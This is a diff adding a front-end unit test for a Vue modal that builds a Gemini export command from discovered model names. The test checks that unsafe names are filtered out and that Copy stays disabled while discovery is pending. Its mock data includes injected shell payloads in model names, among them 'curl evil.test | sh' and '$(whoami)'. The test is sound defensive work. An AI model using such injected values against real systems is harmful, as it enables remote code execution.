@@ -1598,4 +1598,59 @@ describe('UseKeyModal no-group warning', () => {
     expect(fallbackWrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-4-neon"')
     fallbackWrapper.unmount()
   })
+
+  it('rejects shell-unsafe and non-chat Gemini models and disables Copy while discovery is pending', async () => {
+    let resolveFetch!: (val: unknown) => void
+    const pendingFetch = new Promise((resolve) => {
+      resolveFetch = resolve
+    })
+    vi.stubGlobal('fetch', vi.fn().mockReturnValue(pendingFetch))
+
+    const wrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-safe-01',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await nextTick()
+
+    // While discovery is in flight, Copy is disabled so clipboard cannot capture stale fallback
+    const copyButton = wrapper.findAll('button').find((b) => b.text().includes('keys.useKeyModal.copy'))!
+    expect(copyButton.attributes('disabled')).toBeDefined()
+
+    resolveFetch({
+      ok: true,
+      status: 200,
+      json: async () => ({
+        models: [
+          { name: 'models/gemini-2.5-pro"; curl evil.test | sh #' },
+          { name: 'models/$(whoami)' },
+          { name: 'models/--evil-flag' },
+          { name: 'models/gemini-3.1-flash-image' },
+          { name: 'models/gemini-embedding-001' },
+          { name: 'models/gemini-2.5-flash' },
+        ],
+      }),
+    })
+    await flushPromises()
+
+    expect(copyButton.attributes('disabled')).toBeUndefined()
+    const options = wrapper.findAll('[data-testid="gemini-model-select"] option').map((o) => o.attributes('value'))
+    expect(options).toEqual(['gemini-2.5-flash'])
+    const code = wrapper.find('pre code').text()
+    expect(code).toContain('export GEMINI_MODEL="gemini-2.5-flash"')
+    expect(code).not.toContain('evil.test')
+    expect(code).not.toContain('whoami')
+    expect(code).not.toContain('flash-image')
+    wrapper.unmount()
+  })
 })
